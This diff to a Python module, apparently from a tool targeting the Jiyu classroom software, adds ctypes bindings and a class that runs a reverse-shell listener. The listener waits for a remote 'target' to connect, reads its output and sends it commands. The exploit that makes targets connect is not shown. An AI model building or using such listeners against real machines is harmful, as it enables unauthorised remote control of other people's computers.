@@ -76,6 +76,12 @@ _EXPORT_STACK = {
     "JiyuFileServerStart": 4,
     "JiyuFileServerGetStatus": 8,
     "JiyuFileServerStop": 4,
+    "JiyuShellServerStart": 12,
+    "JiyuShellServerConnected": 4,
+    "JiyuShellServerAddress": 12,
+    "JiyuShellServerPoll": 12,
+    "JiyuShellServerSend": 12,
+    "JiyuShellServerStop": 4,
 }
 
 
@@ -215,6 +221,35 @@ def _declare(library):
         ]
         library.JiyuFileServerStop.restype = None
         library.JiyuFileServerStop.argtypes = [ctypes.c_void_p]
+    if hasattr(library, "JiyuShellServerStart"):
+        library.JiyuShellServerStart.restype = ctypes.c_void_p
+        library.JiyuShellServerStart.argtypes = [
+            ctypes.c_char_p,
+            ctypes.c_ushort,
+            ctypes.POINTER(ctypes.c_int),
+        ]
+        library.JiyuShellServerConnected.restype = ctypes.c_int
+        library.JiyuShellServerConnected.argtypes = [ctypes.c_void_p]
+        library.JiyuShellServerAddress.restype = ctypes.c_int
+        library.JiyuShellServerAddress.argtypes = [
+            ctypes.c_void_p,
+            ctypes.c_void_p,
+            ctypes.c_int,
+        ]
+        library.JiyuShellServerPoll.restype = ctypes.c_int
+        library.JiyuShellServerPoll.argtypes = [
+            ctypes.c_void_p,
+            ctypes.c_void_p,
+            ctypes.c_int,
+        ]
+        library.JiyuShellServerSend.restype = ctypes.c_int
+        library.JiyuShellServerSend.argtypes = [
+            ctypes.c_void_p,
+            ctypes.c_char_p,
+            ctypes.c_int,
+        ]
+        library.JiyuShellServerStop.restype = None
+        library.JiyuShellServerStop.argtypes = [ctypes.c_void_p]
 
 
 def _load():
@@ -610,6 +645,77 @@ def file_server_create(bind_host, port, token, paths, sizes):
     if not handle:
         return None
     return NativeFileServer(handle, actual_port.value)
+
+
+class NativeShellServer:
+    """原生反弹终端 TCP 会话句柄。"""
+
+    def __init__(self, handle, port):
+        self._handle = handle
+        self._port = int(port)
+        self._closed = False
+
+    @property
+    def port(self):
+        """实际监听的 TCP 端口。"""
+        return self._port
+
+    def connected(self):
+        """目标是否已连上。"""
+        library = _load()
+        if library is None or self._handle is None:
+            return False
+        return bool(library.JiyuShellServerConnected(self._handle))
+
+    def address(self):
+        """已连接目标的地址。"""
+        library = _load()
+        if library is None or self._handle is None:
+            return ""
+        buffer = ctypes.create_string_buffer(64)
+        copied = library.JiyuShellServerAddress(self._handle, buffer, len(buffer))
+        return buffer.raw[:copied].decode("ascii", "replace")
+
+    def poll(self, limit=65536):
+        """取出并清空积压输出。"""
+        library = _load()
+        if library is None or self._handle is None:
+            return ""
+        buffer = ctypes.create_string_buffer(limit)
+        copied = library.JiyuShellServerPoll(self._handle, buffer, limit)
+        return buffer.raw[:copied].decode("utf-8", "replace")
+
+    def send(self, text):
+        """向目标写一段 UTF-8 文本。"""
+        library = _load()
+        if library is None or self._handle is None:
+            return False
+        payload = text.encode("utf-8")
+        return bool(library.JiyuShellServerSend(self._handle, payload, len(payload)))
+
+    def close(self):
+        """关闭监听与会话，可重复调用。"""
+        if self._closed:
+            return
+        self._closed = True
+        library = _load()
+        if library is not None and self._handle is not None:
+            library.JiyuShellServerStop(self._handle)
+        self._handle = None
+
+
+def shell_server_start(bind_host, port=0):
+    """启动原生反弹终端 TCP 服务。"""
+    library = _load()
+    if library is None or not hasattr(library, "JiyuShellServerStart"):
+        return None
+    actual_port = ctypes.c_int(0)
+    handle = library.JiyuShellServerStart(
+        str(bind_host or "").encode("ascii"), int(port), ctypes.byref(actual_port)
+    )
+    if not handle:
+        return None
+    return NativeShellServer(handle, actual_port.value)
 
 
 def scan(hosts, local_ip=None, progress=None, cancel=None):
